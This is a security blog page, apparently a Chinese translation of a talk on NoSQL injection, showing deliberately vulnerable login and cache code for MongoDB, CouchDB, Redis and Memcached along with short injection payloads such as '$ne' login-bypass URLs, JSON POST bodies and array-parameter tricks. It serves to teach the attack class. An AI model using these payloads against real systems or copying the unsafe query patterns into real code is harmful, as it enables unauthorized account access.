@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介">
+<meta property="og:type" content="article">
+<meta property="og:title" content="NoSql Injection - Patrick Spiegel(翻译)">
+<meta property="og:url" content="https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel/am_overview.png">
+<meta property="article:published_time" content="2019-08-13T02:34:35.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.974Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="NoSql">
+<meta property="article:tag" content="MongoDB">
+<meta property="article:tag" content="Redis">
+<meta property="article:tag" content="Memcached">
+<meta property="article:tag" content="CouchDB">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel/am_overview.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel.html","path":"NoSql-Injection-Patrick-Spiegel.html","title":"NoSql Injection - Patrick Spiegel(翻译)"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>NoSql Injection - Patrick Spiegel(翻译) | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%8E%AF%E5%A2%83"><span class="nav-number">1.0.1.</span> <span class="nav-text">环境</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%9B%AE%E6%A0%87"><span class="nav-number">1.0.2.</span> <span class="nav-text">目标</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%80%BB%E8%A7%88"><span class="nav-number">1.0.3.</span> <span class="nav-text">总览</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%B7%B2%E7%9F%A5%E6%BC%8F%E6%B4%9E"><span class="nav-number">1.0.4.</span> <span class="nav-text">已知漏洞</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#MongoDB-%E7%99%BB%E9%99%86%E7%BB%95%E8%BF%87"><span class="nav-number">1.0.5.</span> <span class="nav-text">MongoDB 登陆绕过</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Redis-%E5%8F%82%E6%95%B0%E9%87%8D%E5%86%99%E6%B3%A8%E5%85%A5"><span class="nav-number">1.0.6.</span> <span class="nav-text">Redis 参数重写注入</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Memcached-%E6%95%B0%E7%BB%84%E6%B3%A8%E5%85%A5"><span class="nav-number">1.0.7.</span> <span class="nav-text">Memcached 数组注入</span></a></li></ol></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/NoSql-Injection-Patrick-Spiegel.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="NoSql Injection - Patrick Spiegel(翻译) | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          NoSql Injection - Patrick Spiegel(翻译)
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-08-13 10:34:35" itemprop="dateCreated datePublished" datetime="2019-08-13T10:34:35+08:00">2019-08-13</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/" itemprop="url" rel="index"><span itemprop="name">安全研究</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><blockquote>
+<p>SCOPE</p>
+</blockquote>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>数据类型</th>
+<th>排名</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>mongoDB</td>
+<td>文档存储</td>
+<td>5.</td>
+</tr>
+<tr>
+<td>redis</td>
+<td>键值对存储</td>
+<td>9.</td>
+</tr>
+<tr>
+<td>memcached</td>
+<td>键值对存储</td>
+<td>23.</td>
+</tr>
+<tr>
+<td>CouchDB</td>
+<td>文档存储</td>
+<td>26.</td>
+</tr>
+</tbody></table>
+<p>node，php，python，ruby等通常使用NoSql数据库，为了更好的利用NoSql注入，需要部署对应的环境来进行测试。</p>
+<blockquote>
+<p>攻击模型</p>
+</blockquote>
+<h4 id="环境"><a href="#环境" class="headerlink" title="环境"></a>环境</h4><ol>
+<li>攻击者需要了解目标应用部署的技术栈，包括应用服务器、驱动、框架和数据库；</li>
+<li>攻击者可以在已授权的正常用户中向服务器端发送任意请求；</li>
+</ol>
+<h4 id="目标"><a href="#目标" class="headerlink" title="目标"></a>目标</h4><ol>
+<li>修改查询参数, 使数据库执行额外的查询；</li>
+<li>可以触发意外的CRUD操作；</li>
+</ol>
+<h4 id="总览"><a href="#总览" class="headerlink" title="总览"></a>总览</h4><p><img src="/NoSql-Injection-Patrick-Spiegel/am_overview.png" alt="am_overview"></p>
+<blockquote>
+<p>NoSql注入 - 攻击者</p>
+</blockquote>
+<ul>
+<li>了解非结构化数据查询语言</li>
+<li>具有多个数据库环境的多样化操作系统</li>
+<li>客户端通过RESTfull接口访问数据库</li>
+</ul>
+<blockquote>
+<p>注入攻击</p>
+</blockquote>
+<h4 id="已知漏洞"><a href="#已知漏洞" class="headerlink" title="已知漏洞"></a>已知漏洞</h4><ul>
+<li>PHP，NodeJs + MongoDB：登陆绕过</li>
+<li>字符串连接依然是json和script参数的问题(读取配置）</li>
+<li>逃避驱动，如:Memcached</li>
+</ul>
+<h4 id="MongoDB-登陆绕过"><a href="#MongoDB-登陆绕过" class="headerlink" title="MongoDB 登陆绕过"></a>MongoDB 登陆绕过</h4><p><strong>nodejs</strong> 登陆绕过</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">// NodeJS with Express.js - 后台代码</span><br><span class="line">db.collection(&quot;users&quot;).find(&#123;</span><br><span class="line">    &quot;user&quot;: req.query.user,</span><br><span class="line">    &quot;password&quot;: req.query.password</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
+
+<p>正常登陆链接: <a target="_blank" rel="noopener" href="https://example.org/login?user=patrick&password=1234">https://example.org/login?user=patrick&amp;password=1234</a><br>exp: <a target="_blank" rel="noopener" href="https://example.org/login?user=patrick&password%5B$ne%5D=">https://example.org/login?user=patrick&amp;password[%24ne]=</a></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">// NodeJS with Express.js - 后台代码</span><br><span class="line">db.collection(&quot;users&quot;).find(&#123;</span><br><span class="line">    &quot;user&quot;: &quot;patrick&quot;,</span><br><span class="line">    &quot;password&quot;: &#123;&quot;&amp;ne&quot;: &quot;&quot;&#125;</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
+
+
+<p>其他语言类似代码:</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// PHP</span></span><br><span class="line"><span class="variable">$collection</span>-&gt;<span class="title function_ invoke__">find</span>(<span class="keyword">array</span>(</span><br><span class="line">    <span class="string">&#x27;user&#x27;</span> =&gt; <span class="variable">$_GET</span>[<span class="string">&#x27;user&#x27;</span>],</span><br><span class="line">    <span class="string">&#x27;password&#x27;</span> =&gt; <span class="variable">$_get</span>[<span class="string">&#x27;password&#x27;</span>]</span><br><span class="line">));</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight ruby"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Ruby on Rails</span></span><br><span class="line">db[<span class="string">&#x27;users&#x27;</span>].find(&#123;</span><br><span class="line">    <span class="symbol">:user</span> =&gt; req.params[<span class="string">&#x27;user&#x27;</span>],</span><br><span class="line">    <span class="symbol">:password</span> =&gt; req.params[<span class="string">&#x27;password&#x27;</span>]</span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Python with Django</span></span><br><span class="line">db.users.find(&#123;</span><br><span class="line">    <span class="string">&quot;user&quot;</span>: request.GET[<span class="string">&#x27;user&#x27;</span>],</span><br><span class="line">    <span class="string">&quot;password&quot;</span>: request.GET[<span class="string">&#x27;password&#x27;</span>]</span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
+
+<p>post请求注入</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># json data</span></span><br><span class="line">POST /login HTTP/1.1</span><br><span class="line">Host: example.org</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Content-Length: 38</span><br><span class="line"></span><br><span class="line">&#123;<span class="string">&#x27;user&#x27;</span>: <span class="string">&#x27;patrick&#x27;</span>, <span class="string">&#x27;password&#x27;</span>: &#123;<span class="string">&#x27;&amp;gt&#x27;</span>: <span class="string">&#x27;&#x27;</span>&#125;&#125;</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># form data</span></span><br><span class="line">POST /login HTTP/1.1</span><br><span class="line">Host: example.org</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Content-Length: 29</span><br><span class="line"></span><br><span class="line">user=Patrick&amp;password[%24ne]=</span><br></pre></td></tr></table></figure>
+
+<h4 id="Redis-参数重写注入"><a href="#Redis-参数重写注入" class="headerlink" title="Redis 参数重写注入"></a>Redis 参数重写注入</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">// NodeJS with Express.js</span><br><span class="line">RedisClient.Exprieat(</span><br><span class="line">    req.query.key,</span><br><span class="line">    new Date(&quot;November 8, 2026 11:13:00&quot;).getTime()</span><br><span class="line">);</span><br></pre></td></tr></table></figure>
+<p>通过注入数组重写所有的参数, 只有NodeJS的Redis驱动受影响。payload: …&#x2F;expire?key[]&#x3D;foo&amp;key[]&#x3D;1117542887</p>
+<p><strong>CounchDB</strong> 登陆绕过</p>
+<p>注入selector查询条件绕过登陆</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">// NodeJS with Express.js</span><br><span class="line">function checkCredentials(user, password, callback) &#123;</span><br><span class="line">    var options = &#123;&#x27;selector&#x27;: &#123;&#x27;user&#x27;: user, &#x27;password&#x27;: password&#125;&#125;;</span><br><span class="line">    couch.use(&#x27;users&#x27;).get(&#x27;_find&#x27;, options, (err, res) =&gt; &#123;</span><br><span class="line">        callback(res.docs.length === 1);</span><br><span class="line">    &#125;);</span><br><span class="line">&#125;</span><br><span class="line">checkCredentials(req.query.user, req.query.password, handleResult);</span><br></pre></td></tr></table></figure>
+<p>payload: login?user&#x3D;patrick&amp;password[%24ne]&#x3D;</p>
+<p>使用特殊的文档<code>__all_docs</code>和未定义的password绕过登陆</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">// NodeJS with Express.js</span><br><span class="line">function checkUser(user, password, callback) &#123;</span><br><span class="line">    nano.use(&#x27;users&#x27;).get(user, (err, res) =&gt; &#123;</span><br><span class="line">        callback(res.password === password);</span><br><span class="line">    &#125;);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">checkUser(req,query.user, req.query.password, handleResult);</span><br></pre></td></tr></table></figure>
+<p>payload: <a target="_blank" rel="noopener" href="https://example.org/login?user=_all_docs">https://example.org/login?user=_all_docs</a></p>
+<h4 id="Memcached-数组注入"><a href="#Memcached-数组注入" class="headerlink" title="Memcached 数组注入"></a>Memcached 数组注入</h4><p>数组注入绕过应用层检查</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">function getCache(key) &#123;</span><br><span class="line">    if (key.indexOf(&#x27;auth_&#x27;) === 0&#123;</span><br><span class="line">        callback(&quot;Invalid key!&quot;);</span><br><span class="line">    &#125; else&#123;</span><br><span class="line">        memcached.get(key, (err, body) =&gt; &#123;</span><br><span class="line">            callback(err || body);</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">getCache(req.query.key, handleResult);</span><br></pre></td></tr></table></figure>
+<p>payload: <a target="_blank" rel="noopener" href="https://example.org/?/getCache?key%5B%5D=auth_patrick">https://example.org?/getCache?key[]=auth_patrick</a></p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/NoSql/" rel="tag"># NoSql</a>
+              <a href="/tags/MongoDB/" rel="tag"># MongoDB</a>
+              <a href="/tags/Redis/" rel="tag"># Redis</a>
+              <a href="/tags/Memcached/" rel="tag"># Memcached</a>
+              <a href="/tags/CouchDB/" rel="tag"># CouchDB</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-linux-Jarvis.html" rel="prev" title="HTB Linux Jarvis">
+                  <i class="fa fa-angle-left"></i> HTB Linux Jarvis
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/HTB-windows-Arkman.html" rel="next" title="HTB-Windows-Arkman">
+                  HTB-Windows-Arkman <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
